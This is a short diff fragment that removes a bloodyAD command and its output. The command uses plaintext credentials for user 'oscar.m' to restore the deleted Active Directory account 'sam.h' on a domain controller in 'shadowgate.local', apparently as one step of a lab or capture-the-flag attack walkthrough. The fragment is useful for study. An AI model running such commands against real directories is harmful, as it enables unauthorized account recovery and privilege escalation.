@@ -1,3 +1,0 @@
-$ bloodyad --host 10.0.27.87 -d shadowgate.local -u oscar.m -p Shadowgate2!2026 set restore sam.h
-
-[+] sam.h has been restored successfully under CN=sam.h,CN=Users,DC=shadowgate,DC=local
